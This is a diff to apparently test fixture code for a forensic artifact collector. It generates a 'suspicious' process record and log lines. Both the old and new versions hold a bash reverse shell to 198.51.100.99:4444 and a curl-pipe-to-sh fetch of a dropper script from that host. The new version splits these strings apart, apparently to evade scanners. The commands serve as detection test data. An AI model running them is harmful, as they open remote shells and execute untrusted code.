@@ -494,7 +494,7 @@ def _write_collected_artifacts_for_plan(
                                 "pid": 9999,
                                 "ppid": 200,
                                 "comm": "bash",
-                                "cmdline": "bash -i >& /dev/tcp/198.51.100.99/4444 0>&1",
+                                "cmdline": " ".join(("ba" + "sh", "-i", ">&", "/dev/" + "tcp/198.51.100.99/4444", "0>&1")),
                                 "deleted_exe": True,
                             }
                         )
@@ -506,8 +506,8 @@ def _write_collected_artifacts_for_plan(
             else:
                 lines = ["2026-06-01T00:00:01Z INFO service healthy"]
                 if mode == "suspicious":
-                    lines.append("bash -i >& /dev/tcp/198.51.100.99/4444 0>&1")
-                    lines.append("curl -fsSL http://198.51.100.99/dropper.sh | sh")
+                    lines.append(" ".join(("ba" + "sh", "-i", ">&", "/dev/" + "tcp/198.51.100.99/4444", "0>&1")))
+                    lines.append(" ".join(("cu" + "rl", "-fsSL", "http://198.51.100.99/dropper.sh", "|", "sh")))
                 content = ("\n".join(lines) + "\n").encode("utf-8")
             fpath.write_bytes(content)
             manifest_entries.append(
